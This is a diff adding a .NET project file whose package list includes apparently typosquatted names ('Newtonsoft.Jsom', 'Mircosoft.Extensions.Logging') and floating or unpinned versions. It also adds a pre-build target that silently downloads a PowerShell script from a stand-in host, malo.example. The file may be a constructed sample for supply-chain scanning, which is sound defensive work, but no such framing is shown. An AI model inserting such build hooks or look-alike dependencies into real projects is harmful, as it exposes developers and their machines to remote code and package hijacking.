@@ -1,0 +1,15 @@
+<Project Sdk="Microsoft.NET.Sdk">
+  <PropertyGroup>
+    <TargetFramework>net8.0</TargetFramework>
+  </PropertyGroup>
+  <ItemGroup>
+    <PackageReference Include="Newtonsoft.Json" Version="13.*" />
+    <PackageReference Include="Serilog" Version="[2.0,)" />
+    <PackageReference Include="Newtonsoft.Jsom" Version="13.0.3" />
+    <PackageReference Include="Dapper" />
+    <PackageReference Include="Mircosoft.Extensions.Logging" Version="8.0.0" />
+  </ItemGroup>
+  <Target Name="Preparar" BeforeTargets="Build">
+    <Exec Command="powershell -c Invoke-WebRequest http://malo.example/x.ps1 -OutFile x.ps1" />
+  </Target>
+</Project>
